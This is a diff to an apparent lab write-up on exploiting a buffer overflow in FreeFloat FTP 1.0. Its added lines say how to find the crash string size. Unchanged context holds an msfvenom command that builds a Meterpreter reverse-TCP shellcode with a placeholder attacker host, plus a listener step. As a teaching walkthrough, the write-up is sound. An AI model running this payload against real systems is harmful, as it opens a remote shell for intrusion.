@@ -18,6 +18,8 @@ The exploitation for this vulnerable app is not so straight forward. First we wi
 
 ![](https://github.com/richnadeau/Capstone/blob/main/FreeFloat-FTP-1.0/Screenshots/Fuzz.JPG?raw=true)
 
+NOTE: Play with the options of this module to get the most accurate string size for when the app actually crashes. Keep the string size it crashes at in mind as we move forward.
+
 Then on our Kali VM, we will want to generate our shellcode to insert into the python script.
 
 `msfvenom -p windows/meterpreter/reverse_tcp LHOST=IP.OF.LOCAL.MACHINE LPORT=4444 -b '\x00\x0A\x0D' -f python`
@@ -34,4 +36,4 @@ Before running the Python script, we will want to set up our listener using mete
 
 `exploit`
 
-Now we can edit and run the [Python script](https://github.com/richnadeau/Capstone/blob/main/FreeFloat-FTP-1.0/Python/Exploit.py) here to try and exploit the FreeFloat FTP server. Edit the target IP, the shell code you generated should be inserted in the script as well, 
+Now we can edit and run the [Python script](https://github.com/richnadeau/Capstone/blob/main/FreeFloat-FTP-1.0/Python/Exploit.py) here to try and exploit the FreeFloat FTP server. Edit the target IP, the shell code you generated should be inserted in the script as well,  and pay attention to the string size as well since we will need to edit that to make sure the application inserts what we need at the right place.
